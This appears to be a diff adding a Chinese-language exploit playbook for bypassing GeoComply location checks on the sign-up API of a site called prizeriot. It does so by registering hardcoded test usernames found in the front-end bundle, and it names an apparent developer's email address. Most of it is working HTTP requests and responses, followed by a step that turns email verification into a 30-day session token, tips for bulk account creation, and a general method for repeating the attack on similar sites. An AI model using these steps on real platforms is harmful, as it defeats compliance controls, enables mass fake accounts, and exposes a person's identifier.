@@ -1,0 +1,126 @@
+# prizeriot 注册接口 GeoComply 位置校验绕过（硬编码测试用户名名单）
+
+## 前置条件
+- 无需任何账号/会话/凭据，无需真实设备位置与 GeoComply SDK 产出的 geopacket
+- 生产入口：https://prizeriot.com（前端同源 /api 代理）
+- Dev 入口：https://dev-api.prizeriot.com（Origin/Referer 用 https://dev.prizeriot.com）
+- 需要一个可收信邮箱（验证链路环节）
+
+## 名单来源
+前端 bundle 中的硬编码测试名单（本目标值）：
+["piyush", "psaxena@trueigtech.com"]
+- 大小写变体生效（piyush / Piyush / PIYUSH），服务端匹配未严格区分或做了小写化。
+- 该名单随前端发版更新，复现前重新拉 bundle 确认，检索关键字：
+  GeoComply / geopacket / x-geo-packet / testUser / testAccount / whitelist / bypass / 4016
+
+## 变体 A：生产 /api/auth/sign-up
+
+### 第一步：确认门禁存在（基线对照）
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+
+{"username":"admin","password":"<符合复杂度的口令>","email":"probe1@example.com"}
+
+预期 → HTTP 400
+{"error":"GeoComplyPacketRequired","message":"We need to verify your location...","code":4016}
+
+### 第二步：排除"随便填个头就能过"
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+x-geo-packet: eyJ0ZXN0IjoxfQ==
+
+{"username":"pr<随机>","password":"<符合复杂度的口令>","email":"pr<随机>@example.com"}
+
+预期 → HTTP 403
+{"error":"GeoComplyLocationFailed","code":4017}
+
+### 第三步：用硬编码测试名单用户名绕过
+POST /api/auth/sign-up HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+
+{"username":"Piyush","password":"<符合复杂度的口令>","email":"<新邮箱>@example.com"}
+
+实测 → HTTP 200
+{"data":{"user":{"userId":13699,"username":"Piyush","isEmailVerified":false,...}},"errors":[]}
+
+无效位置凭证，账号真实落库（连续实测 userId 13697 / 13698 / 13699 / 13700）。
+
+## 变体 B：dev-api.prizeriot.com /api/v1/user/sign-up（可闭环到会话）
+
+dev 库用户名大小写敏感，同一缺陷可换大小写变体反复建号，且可走完真实邮件验证。
+
+### 阴性对照
+POST /api/v1/user/sign-up HTTP/2
+Host: dev-api.prizeriot.com
+Content-Type: application/json
+Origin: https://dev.prizeriot.com
+
+{"username":"testuser","password":"Test@12345","email":"testuser@example.com"}
+
+→ HTTP 400
+{"data":{},"errors":{"statusCode":400,"error":"GeoComplyPacketRequired","code":4016}}
+
+### 绕过（大小写变体命中名单）
+POST /api/v1/user/sign-up HTTP/2
+Host: dev-api.prizeriot.com
+Content-Type: application/json
+Origin: https://dev.prizeriot.com
+
+{"username":"PIYUSH","password":"<符合复杂度的口令>","email":"<自控邮箱>"}
+
+→ HTTP 200
+{"data":{"user":{"userId":2844,"username":"PIYUSH","email":"<自控邮箱>","isEmailVerified":false,...}}}
+
+### 邮件验证闭环
+1) 注册即触发真实 SendGrid 邮件；点击链接 302：
+   Location: https://dev.prizeriot.com/verifyEmail?emailToken=<JWT{userId,iat,exp}>
+2) 直接用 token 调验证接口：
+GET /api/v1/user/verify-email?emailToken=<JWT>
+Host: dev-api.prizeriot.com
+
+→ HTTP 200
+{"data":{"success":true,"link":"https://dev.prizeriot.com/login?emailVerified=true",
+         "accessToken":"<30 天 login JWT, 载荷含 userId/username/type=login>"}}
+
+3) 会话验活：
+GET /api/v1/user
+Host: dev-api.prizeriot.com
+Authorization: Bearer <accessToken>
+
+→ HTTP 200
+{"data":{"userId":2844,
+         "userWallet":[{"balance":"0.00","currencyCode":"RSC"},
+                       {"balance":"5000.00","currencyCode":"GC"},
+                       {"balance":"5.00","currencyCode":"PSC"}],
+         "userDetails":{"veriffStatus":null}}}
+
+token 有效期：iat→exp 相差 2592000s（30 天）。emailToken 的 exp-iat=900s（10 分钟）。
+
+## 判据与失败含义
+| 响应 | 含义 |
+|---|---|
+| 200 + data.user.userId | 绕过成立，账号已创建 |
+| 400 code=4016 GeoComplyPacketRequired | 未命中名单，且未带 packet |
+| 403 code=4017 GeoComplyLocationFailed | 带了 packet 但 GeoComply 侧校验失败（伪造头无效，排除"通用放行"） |
+| 400 其它（口令复杂度/邮箱格式/已存在） | 前置字段校验失败，与位置校验无关，修正字段后重试 |
+| verify-email 400/401 | emailToken 过期（10 分钟）或已使用 |
+
+## 批量建号要点
+- 每次用新的 email 与名单内可接受的用户名变体；userId 递增，说明全部真实落库。
+- 生产侧可用同一套 username/password 走登录；dev 侧建议直接走 emailToken 换 accessToken（更快且不依赖口令策略）。
+- dev 库用户名大小写敏感：PIYUSH / Piyush / piyush 是三条独立记录，可重复利用同一测试名。
+
+## 复用到同类站点的通用手法
+1. 先打一发随机用户名做基线，记录位置/风控错误码（4016/4017 这类业务码最典型）。
+2. 下载站点主 bundle 与注册页 chunk，正则扒字符串常量数组，找厂商/开发者残留测试账号名、邮箱、手机号。
+3. 把候选名逐一回放到注册接口（先只验证一个，避免污染业务数据）。
+4. 命中即证明服务端沿用了前端名单；这属于服务端信任客户端配置造成的鉴权缺陷，而非 GeoComply 被攻破。
+5. 若注册后需邮件验证，检查验证接口是否直接返回会话 token（常见：GET /api/v1/user/verify-email?emailToken=... → accessToken），这能把"建号"升级为"可用会话"。
+
+## 注意
+- 只创建自用测试账号，不改动其他账号；该目标为授权测试范围（task#55）。
+- 本条目不含任何真实口令、session token 或密钥（均已脱敏）。
